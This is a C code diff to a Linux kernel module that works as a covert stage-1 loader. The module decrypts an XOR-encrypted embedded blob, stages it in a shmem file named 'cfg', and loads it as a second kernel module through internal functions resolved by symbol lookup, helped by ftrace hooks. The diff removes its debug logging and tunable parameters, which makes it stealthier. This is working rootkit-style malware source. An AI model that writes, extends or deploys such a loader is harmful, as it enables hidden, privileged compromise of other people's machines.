@@ -33,9 +33,6 @@
 #include <linux/atomic.h>
 #include <linux/sched.h>
 #include <linux/dynamic_debug.h>
-#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,10,0)
-#include <linux/kernel_read_file.h>
-#endif
 #include "../ftrace/ftrace_helper.h"
 
 #ifndef NCH_STAGE2_NAME
@@ -126,17 +123,8 @@ struct nch_load_info {
 };
 #endif
 
-static unsigned int chain_delay_ms;
-static bool seed_debug;
-module_param(chain_delay_ms, uint, 0444);
-MODULE_PARM_DESC(chain_delay_ms, "delay before loading the embedded module");
-module_param(seed_debug, bool, 0444);
-MODULE_PARM_DESC(seed_debug, "diagnostic logging (default off)");
-
-#define SEED_LOG(fmt, ...) do { \
-	if (READ_ONCE(seed_debug)) \
-		pr_info("seed: " fmt, ##__VA_ARGS__); \
-} while (0)
+#define SEED_CHAIN_DELAY_MS 1000
+#define SEED_LOG(fmt, ...) do { } while (0)
 
 typedef unsigned long (*seed_kln_t)(const char *name);
 static seed_kln_t seed_kln;
@@ -186,8 +174,10 @@ static notrace int seed_skip_ret(void *data, struct module *mod)
 
 static notrace char *seed_empty_args(const char __user *s, long n)
 {
-	char *p = kstrdup("", GFP_KERNEL);
+	char *p = kmalloc(1, GFP_KERNEL);
 
+	if (p)
+		p[0] = '\0';
 	return p ? p : ERR_PTR(-ENOMEM);
 }
 
@@ -316,50 +306,28 @@ static void seed_hook_remove(void)
 }
 
 /* ---- stage-2 loader ---- */
-static int seed_load_via_load_module(struct file *f)
+static int seed_call_load_module(void *buf, size_t len, bool *called)
 {
 	typedef int (*nch_load_module_t)(struct nch_load_info *,
 					 const char __user *, int);
 	nch_load_module_t fn;
 	struct nch_load_info info;
-	void *hdr = NULL;
-	long rlen;
-	int ret;
 
-#if LINUX_VERSION_CODE < KERNEL_VERSION(5,10,0)
-	{
-		loff_t rsz = 0;
-
-		ret = kernel_read_file(f, &hdr, &rsz, INT_MAX,
-				       READING_MODULE);
-		rlen = (ret == 0) ? (long)rsz : (long)ret;
-	}
-#else
-	rlen = kernel_read_file(f, 0, &hdr, INT_MAX, NULL,
-				READING_MODULE);
-	ret = (rlen < 0) ? (int)rlen : 0;
-#endif
-	SEED_LOG("kernel_read_file ret=%d rlen=%ld hdr=%d\n",
-		 ret, rlen, hdr != NULL);
-	if (ret)
-		return ret;
-
+	*called = false;
 	fn = (nch_load_module_t)seed_resolve_sym("load_module");
-	SEED_LOG("load_module fn=%d\n", fn != NULL);
-	if (!fn) {
-		vfree(hdr);
+	if (!fn)
 		return -ENOENT;
-	}
 	memset(&info, 0, sizeof(info));
-	info.hdr = (Elf_Ehdr *)hdr;
-	info.len = (unsigned long)rlen;
-	ret = fn(&info, SEED_UARGS_SENTINEL, 0);
-	SEED_LOG("load_module ret=%d\n", ret);
-	return ret;
+	info.hdr = (Elf_Ehdr *)buf;
+	info.len = (unsigned long)len;
+	*called = true;
+	return fn(&info, SEED_UARGS_SENTINEL, 0);
 }
 
 static int seed_load_stage2(void)
 {
+	typedef struct file *(*seed_shmem_setup_t)(const char *, loff_t,
+						    unsigned long);
 	size_t len = (size_t)(seed_blob_data_end - seed_blob_data);
 	unsigned char key[32];
 	unsigned char *buf;
@@ -382,10 +350,18 @@ static int seed_load_stage2(void)
 		buf[off] = seed_blob_data[off] ^ key[off & 31];
 	memzero_explicit(key, sizeof(key));
 
-	f = shmem_file_setup("cfg", (loff_t)len, VM_NORESERVE);
+	{
+		seed_shmem_setup_t setup = (seed_shmem_setup_t)
+			seed_resolve_sym("shmem_file_setup");
+
+		if (!setup) {
+			vfree(buf);
+			return -ENOENT;
+		}
+		f = setup("cfg", (loff_t)len, VM_NORESERVE);
+	}
 	if (IS_ERR(f)) {
 		ret = PTR_ERR(f);
-		SEED_LOG("shmem_file_setup err=%d\n", ret);
 		vfree(buf);
 		return ret;
 	}
@@ -396,13 +372,10 @@ static int seed_load_stage2(void)
 
 		if (w <= 0) {
 			ret = w ? (int)w : -EIO;
-			SEED_LOG("kernel_write err=%d off=%zu\n", ret, off);
 			goto out;
 		}
 		off += (size_t)w;
 	}
-	vfree(buf);
-	buf = NULL;
 
 	WRITE_ONCE(seed_loading, true);
 	smp_wmb();
@@ -412,15 +385,26 @@ static int seed_load_stage2(void)
 					       const char __user *, int);
 		nch_init_file_t fn = (nch_init_file_t)
 			seed_resolve_sym("init_module_from_file");
+		bool called = false;
 
-		SEED_LOG("init_module_from_file fn=%d\n", fn != NULL);
-		if (fn)
+		if (fn) {
+			vfree(buf);
+			buf = NULL;
 			ret = fn(f, SEED_UARGS_SENTINEL, 0);
-		else
-			ret = seed_load_via_load_module(f);
+		} else {
+			ret = seed_call_load_module(buf, len, &called);
+			if (called)
+				buf = NULL; /* load_module frees info.hdr */
+		}
 	}
 #else
-	ret = seed_load_via_load_module(f);
+	{
+		bool called = false;
+
+		ret = seed_call_load_module(buf, len, &called);
+		if (called)
+			buf = NULL; /* load_module frees info.hdr */
+	}
 #endif
 	WRITE_ONCE(seed_loading, false);
 	smp_wmb();
@@ -436,8 +420,7 @@ static int seed_thread_fn(void *arg)
 {
 	int ret;
 
-	if (READ_ONCE(chain_delay_ms))
-		msleep(READ_ONCE(chain_delay_ms));
+	msleep(SEED_CHAIN_DELAY_MS);
 	ret = seed_load_stage2();
 	SEED_LOG("chainload ret=%d\n", ret);
 	seed_hook_remove();
